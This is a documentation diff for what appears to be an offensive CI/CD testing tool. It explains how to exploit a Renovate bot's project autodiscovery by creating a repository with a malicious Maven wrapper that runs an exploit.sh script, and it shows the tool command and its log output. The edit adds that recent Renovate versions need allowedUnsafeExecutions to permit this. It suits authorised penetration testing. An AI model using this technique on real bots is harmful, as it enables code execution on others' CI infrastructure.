@@ -86,9 +86,9 @@ If no Renovate configs are found, blind exploitation might still work: identify 
 
 ## 2. Exploit Autodiscovery with a Malicious Project
 
-The Renovate bot from the example above is configured to autodiscover new projects and does not apply any, or only weak, bypassable filters. You can create a repository with a malicious script that gets executed by the bot.
+The Renovate bot from the example above is configured to autodiscover new projects and does not apply any, or only weak, bypassable filters. Depending on the bot's execution settings, a script in a discovered repository may be executed.
 
-The following command creates a repository that includes an exploit script called `exploit.sh`. Whenever a Renovate bot picks up this repo, the script will be executed.
+The following command creates a repository that includes an exploit script called `exploit.sh`. Recent Renovate versions run it only if the bot's global `allowedUnsafeExecutions` configuration permits `mavenWrapper`; the default does not permit it.
 
 ```bash
 pipeleek gl renovate autodiscovery -u https://gitlab.com -t glpat-[redacted] -v
@@ -98,8 +98,9 @@ pipeleek gl renovate autodiscovery -u https://gitlab.com -t glpat-[redacted] -v
 2025-09-30T07:19:36Z debug Created file fileName=mvnw
 2025-09-30T07:19:36Z debug Created file fileName=.mvn/wrapper/maven-wrapper.properties
 2025-09-30T07:19:37Z debug Created file fileName=exploit.sh
-2025-09-30T07:19:37Z info This exploit works by using an outdated Maven wrapper version that triggers Renovate to run './mvnw wrapper:wrapper'
-2025-09-30T07:19:37Z info When Renovate updates the wrapper, it executes our malicious mvnw script which runs exploit.sh
+2025-09-30T07:19:37Z info This exploit uses an outdated Maven wrapper version to request Renovate to run './mvnw wrapper:wrapper'
+2025-09-30T07:19:37Z info Recent Renovate versions only execute the wrapper when the bot's global allowedUnsafeExecutions permits mavenWrapper
+2025-09-30T07:19:37Z info If permitted, the malicious mvnw script runs exploit.sh
 2025-09-30T07:19:37Z info Make sure to update the exploit.sh script with the actual exploit code
 2025-09-30T07:19:37Z info Then wait until the created project is renovated by the invited Renovate Bot user
 ```
